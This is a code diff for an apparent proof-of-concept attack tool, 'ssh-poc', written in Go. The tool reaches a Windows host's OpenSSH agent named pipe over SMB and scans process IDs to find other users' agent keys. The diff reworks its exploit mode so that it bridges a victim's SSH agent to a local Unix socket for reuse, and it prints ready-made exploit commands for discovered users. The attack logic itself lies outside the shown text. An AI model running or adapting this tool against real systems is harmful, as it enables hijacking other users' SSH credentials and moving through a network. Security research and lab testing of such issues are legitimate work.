@@ -17,7 +17,6 @@ import (
 	smb "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/client"
 	"github.com/TheManticoreProject/Manticore/network/tcp"
 	"github.com/TheManticoreProject/Manticore/windows/credentials"
-	"golang.org/x/term"
 )
 
 const pipeName = "openssh-ssh-agent"
@@ -26,7 +25,7 @@ const helpText = `ssh-poc checks and exercises the Windows OpenSSH agent PID iss
 
 Usage
   ssh-poc analyze CREDENTIAL (--host HOST | --hosts FILE) [OPTIONS]
-  ssh-poc exploit CREDENTIAL --host HOST --target-host HOST --pid PID [OPTIONS]
+  ssh-poc exploit CREDENTIAL --host HOST --pid PID [OPTIONS]
 
 Examples
   ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test
@@ -37,9 +36,7 @@ Examples
   KRB5CCNAME=FILE:/path/to/user.ccache ssh-poc analyze 'EXAMPLE.TEST\testuser' \
     --host labhost.example.test --auth kerberos --kdc dc.example.test
   ssh-poc exploit 'LAB\testuser:your-password' --host labhost.example.test \
-    --target-host sshserver.example.test --pid 4200 --command whoami
-  ssh-poc exploit 'LAB\testuser:your-password' --host labhost.example.test \
-    --target-host sshserver.example.test --pid 4200 --ssh-user 'LAB\victim'
+    --pid 4200
 
 Analysis
   By default, open the agent pipe once using PID 4 to check remote access.
@@ -47,16 +44,14 @@ Analysis
   --scan-pids RANGE   With --find-users, search START-END in steps of four
                       (default 4-10000).
                       User names come from accessible agent-key comments.
+                      Discovered users and exploit commands are always shown.
                       With --debug, findings appear immediately and progress is shown
-                      every five seconds. Results include exploit commands.
+                      every five seconds.
 
 Exploit
-  --target-host HOST  Required SSH destination.
   --pid PID           Required Windows process ID on --host.
-  --ssh-user USER     Override the username inferred from the selected agent's key comments.
-  --ssh-port PORT     SSH destination port (default 22).
-  --command COMMAND   Run one command instead of opening an interactive shell.
-  --host-key SHA256    Expected SSH host-key fingerprint. When omitted, print and accept it.
+  --socket PATH       Local Unix socket path (default: a private temporary directory).
+                      Prints one SSH_AUTH_SOCK export command and serves until stopped.
 
 Targets (choose one)
   --host HOST         Windows SMB host providing the agent pipe.
@@ -66,7 +61,7 @@ Targets (choose one)
                       Kerberos defaults to --kdc as its DNS server.
   --socks URL         SOCKS5 proxy: socks5://[USER:PASS@]HOST:PORT or socks5h://...
                       socks5 resolves destination names here; socks5h lets the proxy resolve.
-                      SMB, SSH, Kerberos and DNS use the proxy. Kerberos/DNS use TCP.
+                      SMB, Kerberos and DNS use the proxy. Kerberos/DNS use TCP.
 
 Authentication
   CREDENTIAL          Required 'DOMAIN\user:password' before the flags. Quote the whole value.
@@ -77,12 +72,13 @@ Authentication
                       Kerberos requires a hostname for --host; IP targets are rejected.
 
 Output
-  --debug             Show detailed analysis steps, errors, users and exploit commands.
-                      Default analysis output is vulnerable or not vulnerable per host.
+  --debug             Show detailed analysis steps, errors and scan progress.
+                      Default output reviews each host and shows Vulnerable,
+                      Not Vulnerable, or a sentence explaining the failure.
   --json              Emit one JSON object per target.
                       Status markers are colored in terminals. Set NO_COLOR=1 to disable.
-  --timeout DURATION  Timeout per target (default 3m). Interactive shells have no
-                      time limit after the SSH session opens.
+  --timeout DURATION  Timeout per target or bridge startup (default 3m).
+                      A running agent bridge has no time limit.
   -h, --help          Show this help.
 
   [*] In progress    [+] Success    [-] Failure
@@ -94,8 +90,7 @@ type request struct {
 	NameServer, Socks                           string
 	CCache                                      string
 	PID                                         uint32
-	SSHUser, SSHHost, Command, HostKey          string
-	SSHPort                                     int
+	Socket                                      string
 	ScanStart, ScanEnd                          uint32
 	FindUsers                                   bool
 }
@@ -106,29 +101,39 @@ type result struct {
 	Pipe           string           `json:"pipe"`
 	Stage          string           `json:"stage"`
 	Status         string           `json:"status"`
+	Outcome        string           `json:"outcome,omitempty"`
 	Error          string           `json:"error,omitempty"`
+	TimeoutStage   string           `json:"timeout_stage,omitempty"`
 	PipeAccessible bool             `json:"pipe_accessible"`
 	Users          []accessibleUser `json:"users,omitempty"`
 	Scanned        uint64           `json:"scanned,omitempty"`
 	Total          uint64           `json:"total,omitempty"`
+	onStage        func(string)
+}
+
+func (res *result) setStage(stage string) {
+	res.Stage = stage
+	if res.onStage != nil {
+		res.onStage(stage)
+	}
 }
 
 func connectAgentSession(req request, res *result, progress func(string)) (client *smb.Client, err error) {
 	spn := ""
 	if req.Auth == "kerberos" {
-		res.Stage = "target"
+		res.setStage("target")
 		name, err := kerberosTargetName(req.Host)
 		if err != nil {
 			return nil, err
 		}
 		spn = "cifs/" + name
 	}
-	res.Stage = "credentials"
+	res.setStage("credentials")
 	creds, err := credentials.NewCredentials(req.Domain, req.Username, req.Password, "")
 	if err != nil {
 		return nil, err
 	}
-	res.Stage = "resolve"
+	res.setStage("resolve")
 	resolver, err := resolverFor(req)
 	if err != nil {
 		return nil, err
@@ -154,7 +159,7 @@ func connectAgentSession(req request, res *result, progress func(string)) (clien
 			return nil, err
 		}
 	}
-	res.Stage = "smb_connect"
+	res.setStage("smb_connect")
 	ctx, cancel := context.WithTimeout(context.Background(), 10*time.Second)
 	defer cancel()
 	socket, err := dialTarget(ctx, req, resolver, "tcp", net.JoinHostPort(destination, "445"))
@@ -173,10 +178,11 @@ func connectAgentSession(req request, res *result, progress func(string)) (clien
 			client.Disconnect()
 		}
 	}()
+	res.setStage("smb_negotiate")
 	if err = client.Negotiate(); err != nil {
 		return client, err
 	}
-	res.Stage = "authenticate"
+	res.setStage("authenticate")
 	account := displayIdentity(req.Domain + `\` + req.Username)
 	if kerberosClient != nil {
 		account = displayIdentity(kerberosClient.Realm() + `\` + kerberosClient.Username())
@@ -194,7 +200,7 @@ func connectAgentSession(req request, res *result, progress func(string)) (clien
 		return client, err
 	}
 	progress("authenticated")
-	res.Stage = "ipc_tree_connect"
+	res.setStage("ipc_tree_connect")
 	if err = client.TreeConnect("IPC$"); err != nil {
 		return client, err
 	}
@@ -208,7 +214,7 @@ func closeAgentSession(client *smb.Client) {
 }
 
 func probeConnected(req request, res *result, client *smb.Client, progress func(string), scanProgress func(scanUpdate)) error {
-	res.Stage = "pipe_open"
+	res.setStage("pipe_open")
 	client.ProcessID = 4
 	handle, err := openAgent(client)
 	if err != nil {
@@ -216,13 +222,15 @@ func probeConnected(req request, res *result, client *smb.Client, progress func(
 	}
 	res.PipeAccessible = true
 	progress("pipe_opened")
+	res.setStage("pipe_close")
 	if err := client.CloseFile(handle); err != nil {
 		return err
 	}
 	if !req.FindUsers {
+		res.setStage("pipe_open")
 		return nil
 	}
-	res.Stage = "accessible_users"
+	res.setStage("accessible_users")
 	progress("accessible_users")
 	res.Users, err = scanUsers(req, client, func(update scanUpdate) {
 		res.Scanned, res.Total = update.Done, update.Total
@@ -236,7 +244,12 @@ func probe(req request, res *result, progress func(string), scanProgress func(sc
 	if err != nil {
 		return err
 	}
-	defer closeAgentSession(client)
+	defer func() {
+		previous := res.Stage
+		res.setStage("session_close")
+		closeAgentSession(client)
+		res.setStage(previous)
+	}()
 	return probeConnected(req, res, client, progress, scanProgress)
 }
 
@@ -265,12 +278,7 @@ func run(args []string) int {
 	options.StringVar(&req.Auth, "auth", "ntlm", "ntlm or kerberos")
 	options.StringVar(&req.KDC, "kdc", "", "KDC hostname or IP address for Kerberos")
 	pid := options.Uint("pid", 0, "target Windows process ID")
-	options.StringVar(&req.SSHUser, "ssh-user", "", "SSH login account")
-	options.StringVar(&req.SSHHost, "target-host", "", "required SSH destination")
-	options.StringVar(&req.SSHHost, "ssh-host", "", "alias for --target-host")
-	options.IntVar(&req.SSHPort, "ssh-port", 22, "SSH destination port")
-	options.StringVar(&req.Command, "command", "", "run a command instead of an interactive shell")
-	options.StringVar(&req.HostKey, "host-key", "", "expected SHA256 SSH host-key fingerprint")
+	options.StringVar(&req.Socket, "socket", "", "local Unix agent socket path")
 	options.BoolVar(&req.FindUsers, "find-users", false, "scan PIDs for accessible agent identities")
 	scanRange := options.String("scan-pids", "4-10000", "inclusive Windows PID range")
 	timeout := options.Duration("timeout", 3*time.Minute, "timeout per target")
@@ -306,8 +314,8 @@ func run(args []string) int {
 		errorf("[-] %v\n", err)
 		return 2
 	}
-	if exploit && (*hostFile != "" || req.SSHHost == "" || *pid == 0 || uint64(*pid) > 0xffffffff || req.SSHPort < 1 || req.SSHPort > 65535 || *jsonOutput) {
-		errorln("[-] exploit requires --host, --target-host and --pid. Use terminal output.")
+	if exploit && (*hostFile != "" || *pid == 0 || uint64(*pid) > 0xffffffff || *jsonOutput) {
+		errorln("[-] exploit requires --host and --pid. Use terminal output.")
 		return 2
 	}
 	provided := make(map[string]bool)
@@ -339,29 +347,25 @@ func run(args []string) int {
 	}
 	if exploit {
 		req.PID = uint32(*pid)
-		if req.Command == "" && !term.IsTerminal(int(os.Stdin.Fd())) {
-			errorln("[-] Interactive shell requires a terminal. Use --command for noninteractive execution.")
-			return 2
-		}
 		var deadlineMu sync.Mutex
-		shellStarted := false
+		bridgeStarted := false
 		deadline := time.AfterFunc(*timeout, func() {
 			deadlineMu.Lock()
 			defer deadlineMu.Unlock()
-			if shellStarted {
+			if bridgeStarted {
 				return
 			}
-			errorf("[-] Exploit exceeded %s\n", *timeout)
+			errorf("[-] Agent bridge startup exceeded %s.\n", *timeout)
 			os.Exit(1)
 		})
 		defer deadline.Stop()
-		onShellStarted := func() {
+		onBridgeStarted := func() {
 			deadlineMu.Lock()
 			defer deadlineMu.Unlock()
-			shellStarted = true
+			bridgeStarted = true
 			deadline.Stop()
 		}
-		if err := exploitSSH(req, *timeout, onShellStarted); err != nil {
+		if err := exploitAgent(req, *debugOutput, onBridgeStarted); err != nil {
 			errorf("[-] %v\n", err)
 			return 1
 		}
@@ -384,13 +388,14 @@ func run(args []string) int {
 	exit := 0
 	for i, host := range hosts {
 		req.Host = host
-		if *debugOutput && !*jsonOutput {
+		if !*jsonOutput {
 			if i > 0 {
 				fmt.Println()
 			}
 			printReview(req)
 		}
 		res := runTarget(executable, req, *timeout, *debugOutput && !*jsonOutput)
+		res.Outcome = analysisOutcome(res)
 		if *jsonOutput {
 			if err := json.NewEncoder(os.Stdout).Encode(res); err != nil {
 				return 2
@@ -400,9 +405,10 @@ func run(args []string) int {
 				printResult(res)
 			}
 			statusln(vulnerabilityResult(res))
-			if *debugOutput {
-				printVulnerableUsers(req, res.Users, credential, os.Args[0], *timeout, provided)
+			if res.PipeAccessible && res.Status != "opened" {
+				statusln(failureResult(res))
 			}
+			printVulnerableUsers(req, res.Users, credential, os.Args[0], *timeout, provided)
 		}
 		if res.Status != "opened" {
 			exit = 1
@@ -437,13 +443,14 @@ func readHosts(path string) ([]string, error) {
 // A child process gives each target a firm deadline, including Kerberos I/O.
 // Credentials are passed through stdin, not copied to the child's arguments.
 type probeEvent struct {
+	Stage    string
 	Progress string
 	Scan     *scanUpdate
 	Result   *result
 }
 
 func runTarget(executable string, req request, timeout time.Duration, progress bool) result {
-	res := result{Host: displayHost(req.Host), Auth: req.Auth, Pipe: pipeName, Stage: "credentials", Status: "failed"}
+	res := result{Host: displayHost(req.Host), Auth: req.Auth, Pipe: pipeName, Stage: "worker_start", Status: "failed"}
 	ctx, cancel := context.WithTimeout(context.Background(), timeout)
 	defer cancel()
 	cmd := exec.CommandContext(ctx, executable, "--probe-worker")
@@ -458,7 +465,11 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 		err = cmd.Start()
 	}
 	if err != nil {
-		res.Stage, res.Error = "worker", err.Error()
+		if ctx.Err() != nil {
+			markTimeout(&res, timeout)
+		} else {
+			res.Stage, res.Error = "worker", err.Error()
+		}
 		return res
 	}
 	decoder := json.NewDecoder(output)
@@ -469,6 +480,9 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 		var event probeEvent
 		if err = decoder.Decode(&event); err != nil {
 			break
+		}
+		if event.Stage != "" {
+			res.Stage = event.Stage
 		}
 		if event.Progress == "pipe_opened" {
 			res.PipeAccessible = true
@@ -505,16 +519,21 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 		return *report
 	}
 	if ctx.Err() != nil {
-		res.Stage, res.Error = "timeout", fmt.Sprintf("check exceeded %s", timeout)
-		if res.Total != 0 {
-			res.Error += fmt.Sprintf(" after %d/%d PID probes; increase --timeout to finish the range", res.Scanned, res.Total)
-		}
+		markTimeout(&res, timeout)
 	} else if waitErr != nil {
 		res.Stage, res.Error = "worker", waitErr.Error()
 	} else {
 		res.Stage, res.Error = "worker", "no result returned"
 	}
 	return res
+}
+
+func markTimeout(res *result, timeout time.Duration) {
+	res.TimeoutStage, res.Stage = res.Stage, "timeout"
+	res.Error = fmt.Sprintf("Timed out while %s. The per-target timeout was %s.", stageOperation(res.TimeoutStage), timeout)
+	if res.Total != 0 {
+		res.Error += fmt.Sprintf(" The last reported PID scan progress was %d of %d probes; increase --timeout to finish the range.", res.Scanned, res.Total)
+	}
 }
 
 func printResult(res result) {
@@ -546,6 +565,7 @@ func worker() int {
 	}
 	encoder := json.NewEncoder(os.Stdout)
 	res := result{Host: displayHost(req.Host), Auth: req.Auth, Pipe: pipeName, Status: "opened"}
+	res.onStage = func(stage string) { _ = encoder.Encode(probeEvent{Stage: stage}) }
 	if err := probe(req, &res, func(stage string) { _ = encoder.Encode(probeEvent{Progress: stage}) }, func(update scanUpdate) { _ = encoder.Encode(probeEvent{Scan: &update}) }); err != nil {
 		res.Status, res.Error = "failed", err.Error()
 	}
